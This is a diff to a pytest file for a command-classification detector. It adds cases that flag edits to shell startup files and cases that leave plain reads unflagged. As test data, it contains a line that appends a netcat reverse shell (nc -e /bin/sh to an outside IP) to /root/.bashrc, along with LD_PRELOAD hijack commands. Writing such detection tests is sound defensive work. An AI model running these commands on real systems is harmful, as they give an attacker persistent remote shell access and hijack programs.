@@ -150,10 +150,28 @@ def test_ssh_message_classification(line, actions):
         ("/usr/bin/vim /etc/ld.so.preload", "ld_preload_hijack"),
         ("/bin/mv /tmp/x /etc/ld.so.preload", "ld_preload_hijack"),
         ("/usr/bin/env LD_PRELOAD=/tmp/evil.so /usr/bin/passwd", "ld_preload_hijack"),
+        ("/bin/sh -c 'echo nc -e /bin/sh 1.2.3.4 9001 >> /root/.bashrc'", "shell_rc_modified"),
+        ("/usr/bin/tee -a /etc/profile.d/update.sh", "shell_rc_modified"),
+        ("/usr/bin/vim /home/alice/.bash_profile", "shell_rc_modified"),
+        ("/bin/sed -i s/x/y/ /etc/bash.bashrc", "shell_rc_modified"),
+        ("/bin/cp /tmp/rc /home/bob/.zshrc", "shell_rc_modified"),
     ],
 )
 def test_command_action_derivation(command, expected):
     assert expected in derive_command_actions(command)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "/usr/bin/cat /root/.bashrc",
+        "/bin/sh -c 'source /etc/profile'",
+        "/usr/bin/grep alias /home/alice/.bashrc",
+        "/usr/bin/ls /etc/profile.d",
+    ],
+)
+def test_shell_rc_modified_not_raised_by_reads(command):
+    assert "shell_rc_modified" not in derive_command_actions(command)
 
 
 @pytest.mark.parametrize(
